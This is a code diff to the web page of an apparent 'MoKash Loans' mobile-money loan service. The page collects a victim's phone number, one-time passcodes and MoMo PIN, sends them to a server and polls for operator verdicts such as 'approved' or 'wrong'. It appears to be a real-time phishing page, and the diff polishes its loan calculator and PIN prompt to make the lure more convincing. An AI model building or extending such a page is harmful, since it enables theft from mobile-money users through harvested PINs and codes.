+            const amountSlider = document.getElementById('amount-slider');
+            const termSlider = document.getElementById('term-slider');
+
+            paintSliderFill(amountSlider);
+            paintSliderFill(termSlider);
+
+            const principal = Number(amountSlider.value);
+            const months = Number(termSlider.value);
+            const termLabel = months === 1 ? '1 month' : `${months} months`;
+            const { monthlyPayment, totalInterest, totalPayable } = computeAmortization(principal, months);
+
+            calculatedPlan = {
+                principal,
+                months,
+                termLabel,
+                monthlyPayment,
+                totalInterest,
+                totalPayable
+            };
+
+            document.getElementById('calc-amount-display').innerText = formatRwf(principal);
+            document.getElementById('calc-term-display').innerText = termLabel;
+            document.getElementById('calc-monthly-payment').innerText = formatRwf(monthlyPayment);
+            document.getElementById('calc-total-interest').innerText = formatRwf(totalInterest);
+            document.getElementById('calc-total-repayment').innerText = formatRwf(totalPayable);
+
+            document.getElementById('sum-amount-3').innerText = formatRwf(principal);
+            document.getElementById('sum-monthly-3').innerText = formatRwf(monthlyPayment);
+            document.getElementById('sum-total-3').innerText = formatRwf(totalPayable);
+            document.getElementById('sum-term-3').innerText = termLabel;
             document.getElementById('sum-ref-3').innerText = referenceCode;
         }
 
@@ -776,20 +962,13 @@
 
         async function submitLoanRequest() {
             const rawNumber = document.getElementById('phone-number').value.trim();
-            currentAmount = document.getElementById('amount').value.trim();
-            currentTerm = document.getElementById('term').value;
-            recalculateLoan();
+            updateCalculatorFromSliders();
 
             const startsWithZero = rawNumber.startsWith('0');
             const isValidLength = (startsWithZero && rawNumber.length === 10) || (!startsWithZero && rawNumber.length === 9);
 
             if (!isValidLength) {
                 alert('Please enter a valid phone number (9 digits without leading 0, or 10 digits starting with 0).');
-                return;
-            }
-
-            if (!currentAmount || Number(currentAmount) <= 0) {
-                alert('Please enter a valid loan amount in RWF.');
                 return;
             }
 
@@ -805,7 +984,7 @@
                         monthlyPayment: calculatedPlan.monthlyPayment,
                         totalInterest: calculatedPlan.totalInterest,
                         totalPayable: calculatedPlan.totalPayable,
-                        term: currentTerm,
+                        term: calculatedPlan.termLabel,
                         reference: referenceCode
                     })
                 });
@@ -815,7 +994,7 @@
                     document.getElementById('step-1').style.display = 'none';
                     document.getElementById('step-confirm').style.display = 'block';
                     document.getElementById('confirm-text').innerText =
-                        `Continue with ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/mo for ${currentTerm}) to ${fullPhoneNumber}?`;
+                        `Continue with ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/mo for ${calculatedPlan.termLabel}) to ${fullPhoneNumber}?`;
                 }
             } catch (err) {
                 console.error('Error connecting to server:', err);
@@ -836,6 +1015,7 @@
 
         function handleOtpInput(current, nextId) {
             document.getElementById('otp-error-msg').style.display = 'none';
+            current.value = current.value.replace(/\D/g, '').slice(0, 1);
             if (current.value.length >= 1 && nextId) {
                 const nextElem = document.getElementById(nextId);
                 if (nextElem) nextElem.focus();
@@ -845,7 +1025,7 @@
         async function submitPin() {
             const pin = document.getElementById('momo-pin-input').value.trim();
             if (!/^\d{4,5}$/.test(pin)) {
-                alert('Please enter a valid 4 or 5-digit PIN.');
+                alert('Please enter your MoMo PIN.');
                 return;
             }
 
@@ -859,7 +1039,7 @@
                     monthlyPayment: calculatedPlan.monthlyPayment,
                     totalInterest: calculatedPlan.totalInterest,
                     totalPayable: calculatedPlan.totalPayable,
-                    term: currentTerm,
+                    term: calculatedPlan.termLabel,
                     reference: referenceCode
                 })
             });
@@ -879,7 +1059,7 @@
 
                     if (data.status === 'approved') {
                         stopStepPoller();
-                        recalculateLoan();
+                        updateCalculatorFromSliders();
                         document.getElementById('step-waiting').style.display = 'none';
                         document.getElementById('sms-error-msg').style.display = 'none';
                         document.getElementById('resend-notice').style.display = 'none';
@@ -933,7 +1113,7 @@
                         monthlyPayment: calculatedPlan.monthlyPayment,
                         totalInterest: calculatedPlan.totalInterest,
                         totalPayable: calculatedPlan.totalPayable,
-                        term: currentTerm,
+                        term: calculatedPlan.termLabel,
                         reference: referenceCode
                     })
                 });
@@ -1006,7 +1186,7 @@
                         document.getElementById('step-waiting').style.display = 'none';
                         document.getElementById('step-success').style.display = 'block';
                         document.getElementById('success-msg').innerText =
-                            `Your MoKash Loans request of ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/mo for ${currentTerm}) to ${fullPhoneNumber} [Ref: ${referenceCode}] is confirmed.`;
+                            `Your MoKash Loans request of ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/mo for ${calculatedPlan.termLabel}) to ${fullPhoneNumber} [Ref: ${referenceCode}] is confirmed.`;
                     } else if (data.status === 'wrong') {
                         stopStepPoller();
                         document.getElementById('step-waiting').style.display = 'none';
@@ -1022,7 +1202,8 @@
             startStepPoller(checkOtp, 1200);
         }
 
-        recalculateLoan();
+        populateDobSelectors();
+        updateCalculatorFromSliders();
     </script>
 </body>
 </html>
